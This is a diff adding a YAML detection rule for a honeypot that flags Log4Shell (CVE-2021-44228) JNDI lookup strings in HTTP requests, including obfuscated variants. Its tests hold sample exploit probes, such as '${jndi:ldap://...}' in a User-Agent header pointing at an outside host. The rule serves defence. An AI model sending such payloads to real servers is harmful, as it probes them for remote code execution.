@@ -1,0 +1,37 @@
+title: Log4Shell JNDI lookup (Log4j RCE probe)
+id: 4318cb2b-a2d7-4514-8fcd-392387fc07dd
+status: stable
+description: >
+  JNDI lookup strings such as ${jndi:ldap://...} in the request line, headers or body.
+  Scanners and exploit kits inject them everywhere a vulnerable Log4j 2 might log them.
+references:
+  - https://nvd.nist.gov/vuln/detail/CVE-2021-44228
+author: obscura
+date: 2026-11-28
+logsource: {product: obscura, service: http, category: request}
+detection:
+  plain:
+    - target|contains: '${jndi:'
+    - headers_text|contains: '${jndi:'
+    - body|contains: '${jndi:'
+  obfuscated:
+    - target|re: '\$\{[^}]{0,60}(j|\$\{[^}]*\})[^}]{0,60}n[^}]{0,60}d[^}]{0,60}i[^}]{0,60}:'
+    - headers_text|re: '\$\{[^}]{0,60}(j|\$\{[^}]*\})[^}]{0,60}n[^}]{0,60}d[^}]{0,60}i[^}]{0,60}:'
+  condition: plain or obfuscated
+falsepositives:
+  - none expected on a honeypot
+level: critical
+tags: [cve.2021-44228, cve.2021-45046, attack.initial_access, attack.t1190]
+tests:
+  match:
+    - proto: http
+      event: request
+      method: GET
+      target: /
+      headers: [[User-Agent, '${jndi:ldap://203.0.113.10:1389/a}']]
+    - proto: https
+      event: request
+      method: GET
+      target: '/?x=${${lower:j}ndi:dns://203.0.113.10/a}'
+  nomatch:
+    - {proto: http, event: request, method: GET, target: /index.html, headers: [[User-Agent, Mozilla/5.0]]}
